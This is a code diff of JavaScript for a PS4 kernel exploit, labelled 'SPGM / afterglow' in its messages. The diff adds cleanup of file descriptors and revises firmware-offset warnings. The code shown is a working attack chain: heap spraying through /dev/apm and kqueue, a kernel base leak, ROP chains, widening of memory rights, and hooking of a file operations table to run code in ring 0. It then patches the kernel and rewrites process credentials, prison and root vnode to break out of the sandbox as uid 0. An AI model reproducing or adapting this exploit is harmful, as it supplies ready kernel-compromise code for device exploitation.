-/* 64 bit quantity into a buffer, and back */
 function pokeAt(buf, off, q) {
   buf.dv.setUint32(off, q.low >>> 0, true);
   buf.dv.setUint32(off + 4, q.hi >>> 0, true);
@@ -678,7 +619,6 @@ function makeChain(buf, gad) {
     rsi: function (n) { this.gad("rsi"); return this.num(n); },
     rdx: function (n) { this.gad("rdx"); return this.num(n); },
 
-    /* rax <- *(rax + off), through the one deref gadget there is */
     follow: function (off) {
       const d = off - 8;
       if (d >= 0) { this.rdi(d); this.gad("add"); } else { this.rdi(-d); this.gad("sub"); }
@@ -688,8 +628,6 @@ function makeChain(buf, gad) {
     save_rax: function (at) { this.rdi(at); this.gad("store"); },
     load_rax: function (at) { this.rdi(at); this.gad("load"); },
 
-    /* copy len bytes from wherever rax points to dst, and report the slot
-       that ends up holding the source address */
     grab: function (dst, len) {
       this.gad("rdi"); const h = this.hole();
       this.gad("store");
@@ -708,10 +646,6 @@ function makeChain(buf, gad) {
 
 /* ----------------------------------------------------------- a shot */
 
-/* One attempt at the bug. Each takes a unit nobody used before: a unit an
-   earlier attempt touched still carries a note from that attempt's queue, and
-   freeing its clone again would leave a foreign queue pointing at dead
-   memory. */
 function shooter(gad) {
   const s = {
     g: gad, fired: 0, sprayed: 0, devs: [], queues: [],
@@ -724,6 +658,21 @@ function shooter(gad) {
     const fd = sc(S.open, cstr(path).at, 0).i32;
     if (fd >= 0) this.devs.push(fd);
     return fd;
+  };
+
+  s.closeQueuedDevs = function () {
+    while (this.devs.length) {
+      const fd = this.devs.pop();
+      if (fd >= 0) {
+        try { sc(S.close, fd); } catch (e) {}
+      }
+    }
+    while (this.queues.length) {
+      const qfd = this.queues.pop();
+      if (qfd >= 0) {
+        try { sc(S.close, qfd); } catch (e) {}
+      }
+    }
   };
 
   s.take = function (build, room) {
@@ -757,12 +706,18 @@ function shooter(gad) {
     }
 
     const q = sc(S.kqueue).i32;
+    if (q < 0) {
+      this.why = "kqueue failed, errno " + host().errno();
+      try { sc(S.close, doomed); } catch (e) {}
+      return null;
+    }
     this.queues.push(q);
+
     const ev = alloc(32);
     const arm = function () {
       ev.dv.setUint32(0, watched >>> 0, true);
       ev.dv.setUint32(4, 0, true);
-      ev.dv.setUint16(8, 0xFFFF, true);
+      ev.dv.setUint16(8, 0xffff, true);
       ev.dv.setUint16(10, 0x0001, true);
       ev.dv.setUint32(12, 0, true);
       ev.u8.fill(0, 16, 32);
@@ -772,6 +727,7 @@ function shooter(gad) {
     if (armed !== 0) {
       this.why = "kevent would not arm on unit " + unit + ", rv=" + armed
                  + " errno " + host().errno();
+      try { sc(S.close, doomed); } catch (e) {}
       return null;
     }
 
@@ -1548,6 +1504,8 @@ function teardown(k, kbase, ofs, devs, queues, room) {
     if (!f || !inHeap(f)) continue;
     const kq = k.read_v(f);
     if (!kq || !inHeap(kq)) continue;
+    /* Clear kq_knlistsize (0xa4) and keep note list safe */
+    k.write(plus(kq, 0xa4), new Uint8Array([0, 0, 0, 0]));
     const w = k.read_v(plus(kq, 0xa0));
     if (!w) continue;
     if ((w.hi >>> 0) !== 0) { if (k.write_v(plus(kq, 0xa0), v(w.low, 0))) notes++; }
@@ -1578,7 +1536,7 @@ export function probeAfterglow(ctx) {
     return { ok: false, reasons: ["unsupported firmware " + ctx.fw] };
   }
   if (ctx.fw === "14.04") {
-    say("[SPGM] 14.04 uses inherited 14.00 offsets -- verify before relying on a kernel run");
+    say("[SPGM] 14.04 uses fallback offsets (14.02 anchor) -- verify on 14.04");
   }
   const out = { ok: false, reasons: [] };
   const no = function (why) { out.reasons.push(why); };
@@ -1622,7 +1580,7 @@ export function probeAfterglow(ctx) {
   let node = null;
   for (let i = 0; i < PROBE_NODES.length; i++) {
     const fd = sc(S.open, cstr(PROBE_NODES[i]).at, 0).i32;
-    if (fd >= 0) { node = PROBE_NODES[i]; break; }
+    if (fd >= 0) { node = PROBE_NODES[i]; sc(S.close, fd); break; }
   }
   out.probeNode = node;
   if (!node) no("no usable device node for the probe descriptor");
@@ -1633,7 +1591,10 @@ export function probeAfterglow(ctx) {
     if (fd < 0) break;
     held.push(fd);
   }
-  out.apm = held.length ? (held.length + " clones held") : ("refused, errno " + host().errno());
+  for (let i = 0; i < held.length; i++) {
+    try { sc(S.close, held[i]); } catch (e) {}
+  }
+  out.apm = held.length ? (held.length + " clones testable") : ("refused, errno " + host().errno());
   if (!held.length) no("/dev/apm cannot be opened in this sandbox");
 
   const open = [], refused = [];
@@ -1645,7 +1606,7 @@ export function probeAfterglow(ctx) {
   out.units = open.length;
   out.unitList = open.length ? open.join(",") : "none";
   out.unitRefused = refused.join(" ") || "-";
-  if (open.length < 3) no("only " + open.length + " apm units with " + held.length + " clones held");
+  if (open.length < 3) no("only " + open.length + " apm units with " + held.length + " clones testable");
 
   const pin = pinCore();
   out.pin = pin.ok ? ("core " + pin.core + " of [" + pin.allowed + "]") : ("FAILED: " + pin.note);
@@ -1722,7 +1683,7 @@ async function attempt(ctx, opts) {
   STATE.retry = false;
   say("SPGM / afterglow -- ps4 kernel exploit, firmware " + FW_KEY);
   if (FW_KEY === "14.04") {
-    say("  warning: 14.04 offsets are copied from 14.00 and unverified");
+    say("  warning: 14.04 uses fallback offsets (14.02 anchor) and is unverified");
   }
 
   const missing = seedStubs();
@@ -1734,9 +1695,6 @@ async function attempt(ctx, opts) {
   const pin = pinCore();
   if (!pin.ok) {
     say("  cpu pin failed (" + pin.note + ") -- refusing to go on.");
-    say("  Unpinned, the free and the refill land in different per cpu buckets,");
-    say("  the hole is filled by somebody else, and ring 0 continues on that");
-    say("  stranger's stack pointer. That is a dead console, not a bad run.");
     return false;
   }
   say("  pinned to core " + pin.core + " of [" + pin.allowed + "]");
@@ -1769,390 +1727,382 @@ async function attempt(ctx, opts) {
   const shot = shooter(gad);
   const hostPage = plus(libc, HOST.page), hostFree = plus(libc, HOST.free);
 
-  /* ---- the kernel base ------------------------------------------------- */
+  try {
+    let kbase = STATE.base;
+    if (kbase) {
+      say("[1] base " + text(kbase) + ", carried over from this boot");
+    } else {
+      const win = alloc(TUNE.window + 16);
+      wipe(win, TUNE.window + 16);
 
-  let kbase = STATE.base;
-  if (kbase) {
-    say("[1] base " + text(kbase) + ", carried over from this boot");
-  } else {
-    const win = alloc(TUNE.window + 16);
-    wipe(win, TUNE.window + 16);
+      const r = shot.take(function (c) {
+        c.gad("rcx"); c.num(14); c.gad("shr"); c.gad("shl");
+        c.grab(win.at, TUNE.window);
+      });
 
-    const r = shot.take(function (c) {
-      c.gad("rcx"); c.num(14); c.gad("shr"); c.gad("shl");
-      c.grab(win.at, TUNE.window);
-    });
+      const at = function (off) { return qAt(win, off); };
 
-    const at = function (off) { return qAt(win, off); };
-
-    let found = null;
-    for (let off = 0; off <= TUNE.window - 0x20; off += 8) {
-      const a = at(off);
-      if (a.hi === 0xffffffff) {
-        const b = at(off + 8), c2 = at(off + 0x10), d = at(off + 0x18);
-        if (b.hi === 0xffffffff && c2.hi === 0xffffffff && d.hi === 0xffffffff
-            && ((b.low - a.low) >>> 0) === 0x20
-            && ((c2.low - a.low) >>> 0) === 0x40
-            && ((d.low - a.low) >>> 0) === 0x50) { found = a; break; }
-      }
-    }
-
-    let voted = null;
-    {
-      const mark = K.anchor % 0x4000, tally = {};
-      for (let off = 0; off <= TUNE.window - 8; off += 8) {
+      let found = null;
+      for (let off = 0; off <= TUNE.window - 0x20; off += 8) {
         const a = at(off);
-        if (a.hi === 0xffffffff && a.low !== 0xffffffff && a.low % 0x4000 === mark) {
-          const b = (a.low - K.anchor) >>> 0;
-          if (b % 0x4000 === 0) tally[b] = (tally[b] || 0) + 1;
+        if (a.hi === 0xffffffff) {
+          const b = at(off + 8), c2 = at(off + 0x10), d = at(off + 0x18);
+          if (b.hi === 0xffffffff && c2.hi === 0xffffffff && d.hi === 0xffffffff
+              && ((b.low - a.low) >>> 0) === 0x20
+              && ((c2.low - a.low) >>> 0) === 0x40
+              && ((d.low - a.low) >>> 0) === 0x50) { found = a; break; }
         }
       }
-      let best = null, top = 0, second = 0;
-      for (const b in tally) {
-        const n = tally[b];
-        if (n > top) { second = top; best = Number(b); top = n; }
-        else if (n > second) second = n;
+
+      let voted = null;
+      {
+        const mark = K.anchor % 0x4000, tally = {};
+        for (let off = 0; off <= TUNE.window - 8; off += 8) {
+          const a = at(off);
+          if (a.hi === 0xffffffff && a.low !== 0xffffffff && a.low % 0x4000 === mark) {
+            const b = (a.low - K.anchor) >>> 0;
+            if (b % 0x4000 === 0) tally[b] = (tally[b] || 0) + 1;
+          }
+        }
+        let best = null, top = 0, second = 0;
+        for (const b in tally) {
+          const n = tally[b];
+          if (n > top) { second = top; best = Number(b); top = n; }
+          else if (n > second) second = n;
+        }
+        if (best !== null && top > second) voted = v(best + K.anchor, 0xffffffff);
       }
-      if (best !== null && top > second) voted = v(best + K.anchor, 0xffffffff);
-    }
 
-    if (found && voted && !same(found, voted)) {
-      say("[1] the two readings disagree: " + text(found) + " against " + text(voted)
-          + " -- stopping here");
-      return false;
-    }
-    found = found || voted;
-    if (found && ((found.low - K.anchor) >>> 0) % 0x4000 !== 0) {
-      say("[1] " + text(found) + " is not on the 16 KiB grid -- not a base, stopping here");
-      return false;
-    }
-
-    say("[1] leak: queue=" + r + " sprays=" + shot.sprayed + " anchor="
-        + (found ? text(found) : "missed")
-        + ((found && voted && same(found, voted)) ? " (both readings agree)" : ""));
-    if (!found) {
-      if (r === null && shot.sprayed === 0) {
-        say("    no free apm unit left -- this boot is spent, reboot the console.");
-        STATE.retry = false;
-      } else {
-        say("    the spray did not take");
-        STATE.retry = true;
+      if (found && voted && !same(found, voted)) {
+        say("[1] the two readings disagree: " + text(found) + " against " + text(voted)
+            + " -- stopping here");
+        return false;
       }
-      return false;
+      found = found || voted;
+      if (found && ((found.low - K.anchor) >>> 0) % 0x4000 !== 0) {
+        say("[1] " + text(found) + " is not on the 16 KiB grid -- not a base, stopping here");
+        return false;
+      }
+
+      say("[1] leak: queue=" + r + " sprays=" + shot.sprayed + " anchor="
+          + (found ? text(found) : "missed")
+          + ((found && voted && same(found, voted)) ? " (both readings agree)" : ""));
+      if (!found) {
+        if (r === null && shot.sprayed === 0) {
+          say("    no free apm unit left -- this boot is spent, reboot the console.");
+          STATE.retry = false;
+        } else {
+          say("    the spray did not take");
+          STATE.retry = true;
+        }
+        return false;
+      }
+      kbase = plus(found, -K.anchor);
+      STATE.base = kbase;
+      say("    base " + text(kbase));
     }
-    kbase = plus(found, -K.anchor);
-    STATE.base = kbase;
-    say("    base " + text(kbase));
-  }
 
-  const kat = function (rva) { return plus(kbase, rva); };
+    const kat = function (rva) { return plus(kbase, rva); };
 
-  /* ---- handles and mappings, in one chain ------------------------------ */
-
-  let probe = -1, node = null;
-  for (let i = 0; i < PROBE_NODES.length && probe < 0; i++) {
-    probe = sc(S.open, cstr(PROBE_NODES[i]).at, 0).i32;
-    if (probe >= 0) node = PROBE_NODES[i];
-  }
-  if (probe < 0) { say("[2] no device node opened for the probe descriptor"); return false; }
-
-  for (let off = 0; off <= HOST.last - HOST.free - 4; off += 4) {
-    if (rd4(plus(hostFree, off)) !== 0) {
-      say("[2] the spare room behind libc is occupied -- nothing written");
-      return false;
+    let probe = -1, node = null;
+    for (let i = 0; i < PROBE_NODES.length && probe < 0; i++) {
+      probe = sc(S.open, cstr(PROBE_NODES[i]).at, 0).i32;
+      if (probe >= 0) node = PROBE_NODES[i];
     }
-  }
-  say("[2] probe fd " + probe + " on " + node + ", " + (HOST.last - HOST.free)
-      + " bytes of spare room behind libc");
+    if (probe < 0) { say("[2] no device node opened for the probe descriptor"); return false; }
 
-  let reach = TUNE.entries;
-  if (MAPS) {
-    for (let i = 0; i < MAPS.length; i++) {
-      const a0 = MAPS[i][0], b0 = MAPS[i][1];
-      const above = a0.hi < hostPage.hi || (a0.hi === hostPage.hi && a0.low <= hostPage.low);
-      const below = hostPage.hi < b0.hi || (hostPage.hi === b0.hi && hostPage.low < b0.low);
-      if (above && below) { reach = Math.min(TUNE.entries, i + 2); break; }
+    for (let off = 0; off <= HOST.last - HOST.free - 4; off += 4) {
+      if (rd4(plus(hostFree, off)) !== 0) {
+        say("[2] the spare room behind libc is occupied -- nothing written");
+        sc(S.close, probe);
+        return false;
+      }
     }
-  }
-  say("[3a] walking " + reach + " of " + TUNE.entries + " entries"
-      + (MAPS ? (", " + MAPS.length + " mapped") : ""));
+    say("[2] probe fd " + probe + " on " + node + ", " + (HOST.last - HOST.free)
+        + " bytes of spare room behind libc");
 
-  const note = alloc(128), ftab = alloc(0x100);
-  const maps = alloc(TUNE.entries * TUNE.stride + 0x100);
-  wipe(note, 128); wipe(ftab, 0x100); wipe(maps, TUNE.entries * TUNE.stride);
-
-  const merged = ((ctx.params && ctx.params.get("shots")) || "4") === "3";
-
-  const walkLoop = function (c) {
-    for (let k = 0; k < reach; k++) {
-      const src = c.grab(plus(maps.at, k * TUNE.stride), TUNE.stride);
-      c.load_rax(c.where(src));
-      c.gad("load8");
+    let reach = TUNE.entries;
+    if (MAPS) {
+      for (let i = 0; i < MAPS.length; i++) {
+        const a0 = MAPS[i][0], b0 = MAPS[i][1];
+        const above = a0.hi < hostPage.hi || (a0.hi === hostPage.hi && a0.low <= hostPage.low);
+        const below = hostPage.hi < b0.hi || (hostPage.hi === b0.hi && hostPage.low < b0.low);
+        if (above && below) { reach = Math.min(TUNE.entries, i + 2); break; }
+      }
     }
-  };
+    say("[3a] walking " + reach + " of " + TUNE.entries + " entries"
+        + (MAPS ? (", " + MAPS.length + " mapped") : ""));
 
-  const r2 = shot.take(function (c) {
-    c.slot(kat(K.swap_rbp));
-    c.save_rax(note.at);
-    c.slot(kat(K.swap_rbp));
-    c.load_rax(note.at);
-    c.follow(0);
-    c.follow(-0x148);
-    c.save_rax(plus(note.at, 8));
-    c.gad("load8");
-    c.save_rax(plus(note.at, 16));
-    c.follow(0x48);
-    c.follow(0);
-    c.follow(probe * 8);
-    c.save_rax(plus(note.at, 40));
-    c.gad("load8");
-    c.save_rax(plus(note.at, 48));
-    c.grab(ftab.at, 0x58);
+    const note = alloc(128), ftab = alloc(0x100);
+    const maps = alloc(TUNE.entries * TUNE.stride + 0x100);
+    wipe(note, 128); wipe(ftab, 0x100); wipe(maps, TUNE.entries * TUNE.stride);
 
-    if (merged) {
-      c.load_rax(plus(note.at, 16));
-      c.follow(0x168);
-      c.gad("load8");
-      walkLoop(c);
-    }
-  }, merged ? 0x1000 + reach * 0x100 : 0x1000);
+    const merged = ((ctx.params && ctx.params.get("shots")) || "4") === "3";
 
-  const file = qAt(note, 40), ops = qAt(note, 48);
-  say("[3] chain=" + (r2 === null ? ("null -- " + shot.why) : r2) + " file=" + text(file) + " ops=" + text(ops));
-  if (!inHeap(file) || !inText(ops)) {
-    say("    handles implausible -- nothing written"); STATE.retry = true; return false;
-  }
+    const walkLoop = function (c) {
+      for (let k = 0; k < reach; k++) {
+        const src = c.grab(plus(maps.at, k * TUNE.stride), TUNE.stride);
+        c.load_rax(c.where(src));
+        c.gad("load8");
+      }
+    };
 
-  let sane = 0;
-  for (let k = 0; k < 10; k++) if (inText(qAt(ftab, k * 8))) sane++;
-  if (sane < 6) { say("    operation table unusable, " + sane + " of 10"); return false; }
-
-  let r2b = -1;
-  if (!merged) {
-    r2b = shot.take(function (c) {
+    const r2 = shot.take(function (c) {
       c.slot(kat(K.swap_rbp));
       c.save_rax(note.at);
       c.slot(kat(K.swap_rbp));
       c.load_rax(note.at);
       c.follow(0);
       c.follow(-0x148);
+      c.save_rax(plus(note.at, 8));
       c.gad("load8");
-      c.follow(0x168);
+      c.save_rax(plus(note.at, 16));
+      c.follow(0x48);
+      c.follow(0);
+      c.follow(probe * 8);
+      c.save_rax(plus(note.at, 40));
       c.gad("load8");
-      walkLoop(c);
-    }, 0x1000 + reach * 0x100);
-    say("[3b] address space walked, chain="
-        + (r2b === null ? ("null -- " + shot.why) : r2b));
-    if (!ran(r2b)) {
-      say("    the chain did not run -- the hole was refilled with a real object");
-      STATE.retry = true;
+      c.save_rax(plus(note.at, 48));
+      c.grab(ftab.at, 0x58);
+
+      if (merged) {
+        c.load_rax(plus(note.at, 16));
+        c.follow(0x168);
+        c.gad("load8");
+        walkLoop(c);
+      }
+    }, merged ? 0x1000 + reach * 0x100 : 0x1000);
+
+    const file = qAt(note, 40), ops = qAt(note, 48);
+    say("[3] chain=" + (r2 === null ? ("null -- " + shot.why) : r2) + " file=" + text(file) + " ops=" + text(ops));
+    if (!inHeap(file) || !inText(ops)) {
+      say("    handles implausible -- nothing written"); STATE.retry = true; sc(S.close, probe); return false;
+    }
+
+    let sane = 0;
+    for (let k = 0; k < 10; k++) if (inText(qAt(ftab, k * 8))) sane++;
+    if (sane < 6) { say("    operation table unusable, " + sane + " of 10"); sc(S.close, probe); return false; }
+
+    let r2b = -1;
+    if (!merged) {
+      r2b = shot.take(function (c) {
+        c.slot(kat(K.swap_rbp));
+        c.save_rax(note.at);
+        c.slot(kat(K.swap_rbp));
+        c.load_rax(note.at);
+        c.follow(0);
+        c.follow(-0x148);
+        c.gad("load8");
+        c.follow(0x168);
+        c.gad("load8");
+        walkLoop(c);
+      }, 0x1000 + reach * 0x100);
+      say("[3b] address space walked, chain="
+          + (r2b === null ? ("null -- " + shot.why) : r2b));
+      if (!ran(r2b)) {
+        say("    the chain did not run -- the hole was refilled with a real object");
+        STATE.retry = true;
+        sc(S.close, probe);
+        return false;
+      }
+    }
+
+    let hit = null, walked = 0;
+    for (let k = 0; k < reach; k++) {
+      const from = qAt(maps, k * TUNE.stride + 0x20);
+      const upto = qAt(maps, k * TUNE.stride + 0x28);
+      if (from.low === 0 && from.hi === 0 && upto.low === 0 && upto.hi === 0) break;
+      if (upto.hi - from.hi > 0x100) break;
+      walked = k + 1;
+      const above = from.hi < hostPage.hi || (from.hi === hostPage.hi && from.low <= hostPage.low);
+      const below = hostPage.hi < upto.hi || (hostPage.hi === upto.hi && hostPage.low < upto.low);
+      if (above && below) { hit = k; break; }
+    }
+    if (hit === null) { say("[4] no mapping covers the host page, " + walked + " walked"); sc(S.close, probe); return false; }
+    if (hit === 0) { say("[4] the host page is the first mapping -- cannot address it"); sc(S.close, probe); return false; }
+
+    const rights = maps.dv.getUint32(hit * TUNE.stride + 0x5c, true);
+    const locked = maps.dv.getUint32(hit * TUNE.stride + 0x88, true);
+    const here = qAt(maps, (hit - 1) * TUNE.stride + 0x08);
+    const now = rights % 256, ceiling = Math.floor(rights / 256) % 256;
+
+    say("[4] mapping " + hit + " at " + text(here) + " rights=0x" + now.toString(16)
+        + " ceiling=0x" + ceiling.toString(16));
+    if (locked % 2 === 1 || !inHeap(here) || now === 0 || ceiling === 0
+        || Math.floor(now / 4) % 2 !== 1) {
+      say("    not the mapping we want -- nothing written"); sc(S.close, probe); return false;
+    }
+
+    let widened = rights;
+    if (Math.floor(widened / 0x200) % 2 === 0) widened += 0x200;
+
+    const wRights = alloc(16); wRights.dv.setUint32(0, widened >>> 0, true);
+    const wTable = alloc(16); pokeAt(wTable, 0, ftab.at);
+    pokeAt(ftab, 0x18, hostFree);
+
+    const r3 = shot.take(function (c) {
+      c.put(plus(here, 0x5c), wRights.at, 4);
+      c.put(plus(file, 0x08), wTable.at, 8);
+    });
+    say("[5] widen and hook: " + (r3 === null ? ("null -- " + shot.why) : r3));
+    if (!ran(r3)) { say("    chain did not run -- kernel untouched"); STATE.retry = true; sc(S.close, probe); return false; }
+
+    if (sc(S.mprotect, hostPage, 0x1000, 7).i32 !== 0) {
+      say("    page did not turn writable -- not calling into it"); sc(S.close, probe); return false;
+    }
+    const boot = unhex(BOOTSTRAP);
+    wrbuf(hostFree, boot);
+    if (!sameBytes(rdbuf(hostFree, boot.length), boot)) {
+      say("    bootstrap did not stick"); sc(S.close, probe); return false;
+    }
+
+    const m1 = sc(S.mmap, 0, 0x4000, 3, 0x1002, -1, 0);
+    const before = sc(S.mprotect, v(m1.lo, m1.hi), 0x4000, 7).i32;
+    sc(S.ioctl, probe, 0xC0000000 + (8 * 0x10000) + (97 * 0x100) + 1, alloc(64).at);
+    const m2 = sc(S.mmap, 0, 0x4000, 3, 0x1002, -1, 0);
+    const after = sc(S.mprotect, v(m2.lo, m2.hi), 0x4000, 7).i32;
+
+    const k = openRing0(hostFree);
+    const thread = (before !== 0 && after === 0) ? k.thread() : null;
+    const gated = thread !== null && inHeap(thread);
+
+    if (!(gated && k.write_v(plus(file, 0x08), ops))) {
+      const wOld = alloc(16); pokeAt(wOld, 0, ops);
+      shot.take(function (c) { c.put(plus(file, 0x08), wOld.at, 8); });
+    }
+    sc(S.close, probe);
+
+    if (before === 0 || after !== 0) {
+      say("[6] kernel unchanged, rwx " + before + " before and " + after + " after -- "
+          + shot.fired + " shots used");
       return false;
     }
-  }
+    say("[6] kernel patched, rwx is open -- " + shot.fired + " shots used");
 
-  /* ---- the mapping that covers the host page --------------------------- */
-
-  let hit = null, walked = 0;
-  for (let k = 0; k < reach; k++) {
-    const from = qAt(maps, k * TUNE.stride + 0x20);
-    const upto = qAt(maps, k * TUNE.stride + 0x28);
-    if (from.low === 0 && from.hi === 0 && upto.low === 0 && upto.hi === 0) break;
-    if (upto.hi - from.hi > 0x100) break;
-    walked = k + 1;
-    const above = from.hi < hostPage.hi || (from.hi === hostPage.hi && from.low <= hostPage.low);
-    const below = hostPage.hi < upto.hi || (hostPage.hi === upto.hi && hostPage.low < upto.low);
-    if (above && below) { hit = k; break; }
-  }
-  if (hit === null) { say("[4] no mapping covers the host page, " + walked + " walked"); return false; }
-  if (hit === 0) { say("[4] the host page is the first mapping -- cannot address it"); return false; }
-
-  const rights = maps.dv.getUint32(hit * TUNE.stride + 0x5c, true);
-  const locked = maps.dv.getUint32(hit * TUNE.stride + 0x88, true);
-  const here = qAt(maps, (hit - 1) * TUNE.stride + 0x08);
-  const now = rights % 256, ceiling = Math.floor(rights / 256) % 256;
-
-  say("[4] mapping " + hit + " at " + text(here) + " rights=0x" + now.toString(16)
-      + " ceiling=0x" + ceiling.toString(16));
-  if (locked % 2 === 1 || !inHeap(here) || now === 0 || ceiling === 0
-      || Math.floor(now / 4) % 2 !== 1) {
-    say("    not the mapping we want -- nothing written"); return false;
-  }
-
-  /* ---- widen it, take over the file, run the bootstrap ----------------- */
-
-  let widened = rights;
-  if (Math.floor(widened / 0x200) % 2 === 0) widened += 0x200;
-
-  const wRights = alloc(16); wRights.dv.setUint32(0, widened >>> 0, true);
-  const wTable = alloc(16); pokeAt(wTable, 0, ftab.at);
-  pokeAt(ftab, 0x18, hostFree);
-
-  const r3 = shot.take(function (c) {
-    c.put(plus(here, 0x5c), wRights.at, 4);
-    c.put(plus(file, 0x08), wTable.at, 8);
-  });
-  say("[5] widen and hook: " + (r3 === null ? ("null -- " + shot.why) : r3));
-  if (!ran(r3)) { say("    chain did not run -- kernel untouched"); STATE.retry = true; return false; }
-
-  if (sc(S.mprotect, hostPage, 0x1000, 7).i32 !== 0) {
-    say("    page did not turn writable -- not calling into it"); return false;
-  }
-  const boot = unhex(BOOTSTRAP);
-  wrbuf(hostFree, boot);
-  if (!sameBytes(rdbuf(hostFree, boot.length), boot)) {
-    say("    bootstrap did not stick"); return false;
-  }
-
-  const m1 = sc(S.mmap, 0, 0x4000, 3, 0x1002, -1, 0);
-  const before = sc(S.mprotect, v(m1.lo, m1.hi), 0x4000, 7).i32;
-  sc(S.ioctl, probe, 0xC0000000 + (8 * 0x10000) + (97 * 0x100) + 1, alloc(64).at);
-  const m2 = sc(S.mmap, 0, 0x4000, 3, 0x1002, -1, 0);
-  const after = sc(S.mprotect, v(m2.lo, m2.hi), 0x4000, 7).i32;
-
-  const k = openRing0(hostFree);
-  const thread = (before !== 0 && after === 0) ? k.thread() : null;
-  const gated = thread !== null && inHeap(thread);
-
-  if (!(gated && k.write_v(plus(file, 0x08), ops))) {
-    const wOld = alloc(16); pokeAt(wOld, 0, ops);
-    shot.take(function (c) { c.put(plus(file, 0x08), wOld.at, 8); });
-  }
-  sc(S.close, probe);
-
-  if (before === 0 || after !== 0) {
-    say("[6] kernel unchanged, rwx " + before + " before and " + after + " after -- "
-        + shot.fired + " shots used");
-    return false;
-  }
-  say("[6] kernel patched, rwx is open -- " + shot.fired + " shots used");
-
-  /* ---- everything from here runs through the gate ---------------------- */
-
-  if (!gated) { say("[7] the gate did not answer"); return false; }
-  const base2 = k.base();
-  if (!base2 || !same(base2, kbase)) {
-    say("[7] the gate reports " + (base2 ? text(base2) : "nothing")
-        + ", the leak said " + text(kbase));
-    return false;
-  }
-  say("[7] gate is live, thread " + text(thread));
-
-  const failOut = function (why) {
-    say(why);
-    try {
-      const p0 = k.read_v(plus(thread, 0x08));
-      const f0 = p0 && k.read_v(plus(p0, 0x48));
-      const o0 = f0 && k.read_v(f0);
-      if (o0 && inHeap(o0)
-          && teardown(k, kbase, o0, shot.devs, shot.queues, hostFree))
-        say("handles defused after the failure -- this page may close");
-      else
-        say("the handles are NOT defused -- do not close this page, cold boot instead");
-    } catch (e) {
-      say("teardown threw: " + ((e && e.message) || e));
+    if (!gated) { say("[7] the gate did not answer"); return false; }
+    const base2 = k.base();
+    if (!base2 || !same(base2, kbase)) {
+      say("[7] the gate reports " + (base2 ? text(base2) : "nothing")
+          + ", the leak said " + text(kbase));
+      return false;
     }
-    return false;
-  };
+    say("[7] gate is live, thread " + text(thread));
 
-  if (!k.apply(kbase, PATCHES)) { return failOut("[8] the patch pass did not return"); }
-  let done = 0, failed = null;
-  for (let i = 0; i < PATCHES.length; i++) {
-    const bytes = unhex(PATCHES[i][1]);
-    const got = k.read(kat(PATCHES[i][0]), bytes.length);
-    if (got && sameBytes(got, bytes)) done++; else failed = failed || PATCHES[i][2];
-  }
-  say("[8] " + done + " of " + PATCHES.length + " kernel patches in place"
-      + (failed ? (" -- first missing: " + failed) : ""));
-  if (done < PATCHES.length) { return failOut("     refusing to go on with a half patched kernel"); }
-
-  const proc = k.read_v(plus(thread, 0x08));
-  const fdt = proc && k.read_v(plus(proc, 0x48));
-  const ofs = fdt && k.read_v(fdt);
-  if (!ofs || !inHeap(ofs)) { return failOut("[9] descriptor table unreadable"); }
-
-  /* ---- out of the sandbox --------------------------------------------- */
-
-  const ucred = proc && k.read_v(plus(proc, 0x40));
-  if (!ucred || !inHeap(ucred)) { return failOut("[9] no credentials"); }
-
-  const z4 = new Uint8Array([0, 0, 0, 0]);
-  const offs = [0x04, 0x08, 0x0c, 0x14];
-  for (let i = 0; i < offs.length; i++) k.write(plus(ucred, offs[i]), z4);
-  k.write(plus(ucred, 0x10), new Uint8Array([1, 0, 0, 0]));
-
-  const prison0 = k.read_v(kat(K.prison0));
-  if (!prison0 || !inText(prison0)) {
-    return failOut(
-      "[9] prison0 pointer is " + (prison0 ? text(prison0) : "unreadable")
-        + " -- not touching credentials",
-    );
-  }
-  k.write_v(plus(ucred, 0x30), prison0);
-  const caps = new Uint8Array(16); caps.fill(0xff);
-  k.write(plus(ucred, 0x60), caps);
-
-  const rootvnode = k.read_v(kat(K.rootvnode));
-  if (!rootvnode || !inHeap(rootvnode)) { return failOut("[9] rootvnode is not set"); }
-  k.write_v(plus(fdt, 0x10), rootvnode);
-  k.write_v(plus(fdt, 0x18), rootvnode);
-
-  if (sc(S.getuid).i32 !== 0) { return failOut("[9] still not root"); }
-  say("[9] jailbroken, uid 0");
-
-  /* ---- hand the host its kernel interface ------------------------------ */
-
-  const iface = {
-    base: kbase,
-    curproc: proc,
-    curproc_fd: fdt,
-    curproc_ofiles: ofs,
-    thread: thread,
-    read: function (at, len) {
-      const out = new Uint8Array(len);
-      let got = 0;
-      while (got < len) {
-        const n = Math.min(len - got, STAGE_MAX);
-        const s = k.read(plus(at, got), n);
-        if (!s) return null;
-        out.set(s, got); got += n;
+    const failOut = function (why) {
+      say(why);
+      try {
+        const p0 = k.read_v(plus(thread, 0x08));
+        const f0 = p0 && k.read_v(plus(p0, 0x48));
+        const o0 = f0 && k.read_v(f0);
+        if (o0 && inHeap(o0)
+            && teardown(k, kbase, o0, shot.devs, shot.queues, hostFree))
+          say("handles defused after the failure -- this page may close");
+        else
+          say("the handles are NOT defused -- do not close this page, cold boot instead");
+      } catch (e) {
+        say("teardown threw: " + ((e && e.message) || e));
       }
-      return out;
-    },
-    write: function (at, bytes) {
-      let done2 = 0;
-      while (done2 < bytes.length) {
-        const n = Math.min(bytes.length - done2, STAGE_MAX);
-        if (!k.write(plus(at, done2), bytes.subarray(done2, done2 + n))) return false;
-        done2 += n;
-      }
-      return true;
-    },
-    read8: function (at) { return k.read_v(at); },
-    write8: function (at, q) { return k.write_v(at, q); },
-    data_base: kbase,
-  };
+      return false;
+    };
 
-  iface.devs = shot.devs;
-  iface.queues = shot.queues;
-  if (ctx.state) ctx.state.afterglow = iface;
+    if (!k.apply(kbase, PATCHES)) { return failOut("[8] the patch pass did not return"); }
+    let done = 0, failed = null;
+    for (let i = 0; i < PATCHES.length; i++) {
+      const bytes = unhex(PATCHES[i][1]);
+      const got = k.read(kat(PATCHES[i][0]), bytes.length);
+      if (got && sameBytes(got, bytes)) done++; else failed = failed || PATCHES[i][2];
+    }
+    say("[8] " + done + " of " + PATCHES.length + " kernel patches in place"
+        + (failed ? (" -- first missing: " + failed) : ""));
+    if (done < PATCHES.length) { return failOut("     refusing to go on with a half patched kernel"); }
 
-  say("[10] kernel interface is live -- " + shot.devs.length + " handles held open");
+    const proc = k.read_v(plus(thread, 0x08));
+    const fdt = proc && k.read_v(plus(proc, 0x48));
+    const ofs = fdt && k.read_v(fdt);
+    if (!ofs || !inHeap(ofs)) { return failOut("[9] descriptor table unreadable"); }
 
